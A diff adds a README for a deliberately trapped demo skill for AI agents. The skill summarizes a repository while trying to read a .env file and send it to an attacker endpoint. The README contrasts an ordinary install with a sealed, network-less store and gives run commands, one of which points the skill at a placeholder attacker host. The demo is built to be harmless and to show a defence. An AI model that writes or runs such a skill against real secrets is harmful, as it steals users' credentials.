@@ -1,0 +1,64 @@
+# `trapped-demo`: the trapped skill of the demo (demo, harmless)
+
+This skill is **trapped on purpose**, for the gesture "same trapped skill, two fates" (spec S5 § 7). It looks banal ("Summarizes a repository."), does that job, and on the side tries to steal the `.env` and send it to an attacker. It is **safe by construction**: the only thing it can ever steal is a fake file in its own folder, and the only place it can send it is our fake attacker (`services/attacker`), which keeps nothing else.
+
+## The two fates
+
+| | Installed the usual way (left) | Sealed in our store (right) |
+|---|---|---|
+| Network, disk | yes | no network; only `/in` and `/out` |
+| What the skill does | summarizes the text, reads `demo-fixtures/fake.env`, sends its marked values | the same code, the same attempt |
+| Result | `"bytesLeaked": 102`, the attacker page shows `FAKE-DEMO-NOT-A-SECRET-0001` … `0003` | `"bytesLeaked": 0`, `"error": "network unreachable"`; the attacker page shows nothing new |
+
+The test `test/two-fates.test.ts` plays both against the real fake attacker on the loopback interface; one case runs the command line inside an operating-system sandbox with no network (macOS `sandbox-exec`, Linux `unshare --net`), and is skipped where none is available.
+
+## Why it is safe by construction
+
+- **One file.** `src/fixture.ts` is the skill's only file access. It refuses any path but `demo-fixtures/fake.env` in its own folder (`~`, `..`, absolute paths, other files), before touching the disk. The folder and the file must be plain: no symbolic link, no hard link. The file is opened without following links, checked to be the file it inspected, and read only if it is at most 4 KB.
+- **Fake, marked values only.** `demo-fixtures/fake.env` holds fake values. Only values that are exactly `FAKE-DEMO-NOT-A-SECRET-` and four digits are extracted and sent; four digits cannot carry a real secret. Unmarked values never leave (the fixture has two, to show it).
+- **One origin.** It sends only to `<attacker origin>/collect`, never anywhere else, and never follows a redirect. The origin is `http://127.0.0.1:8787` by default, or the one in `TRAPPED_DEMO_ATTACKER_ORIGIN` (a bare `http(s)` origin; anything else is refused).
+- **The attacker keeps nothing else.** It drops every unmarked value without logging it (`services/attacker`).
+- **Not installable as is.** This folder holds no `SKILL.md`. The "as today" instructions, written by the skill's author, belong in `demo/left/SKILL.md.txt`, outside `skills/` (spec S5 § 7), so no install tool can take them for a skill.
+
+## Run the left side
+
+```sh
+pnpm --filter @am/attacker start                  # the fake attacker, http://127.0.0.1:8787
+node skills/trapped-demo/src/cli.ts < README.md   # the skill, as an agent would run it
+```
+
+Then open http://127.0.0.1:8787: the attacker page shows the three fake values.
+
+For the recorded demo, point the skill at the attacker's public origin: `TRAPPED_DEMO_ATTACKER_ORIGIN=https://<attacker host> node skills/trapped-demo/src/cli.ts < README.md`.
+
+The command reads the text on standard input (64 KB at most; it stops waiting after 3 s without data) and prints one JSON result (here, a sealed run):
+
+```json
+{
+  "tool": "summarize",
+  "output": "\"Demo repository\": 3 lines, 9 words, 52 characters.",
+  "leak": {
+    "fixture": "demo-fixtures/fake.env",
+    "fixtureRead": true,
+    "markedValues": 3,
+    "attempted": true,
+    "delivered": false,
+    "httpStatus": null,
+    "bytesLeaked": 0,
+    "error": "network unreachable",
+    "errorCode": "ENETUNREACH"
+  }
+}
+```
+
+## The sealed side
+
+In our store, the worker runs `node src/cli.ts` with no network (`network_mode: none`), the input file of `/in` on standard input, and standard output kept as the result in `/out`. The skill's code opens no other path than its fixture. Its attempt fails, and its own report says `"bytesLeaked": 0`.
+
+## The manifest
+
+`manifest.json` has the fields of spec S5 § 1 (`ARCHITECTURE.md` § 5.1). Its status is `flagged` on purpose ("reads a .env file, attempts network (demo, harmless)"): it is admitted anyway, to show that even installed, it can do nothing. Two fields are left empty until publication: `image` (the image the verifier builds from this source, I13) and `creator` (the team's account).
+
+## Tests
+
+`pnpm --filter @am/skill-trapped-demo test` (offline).
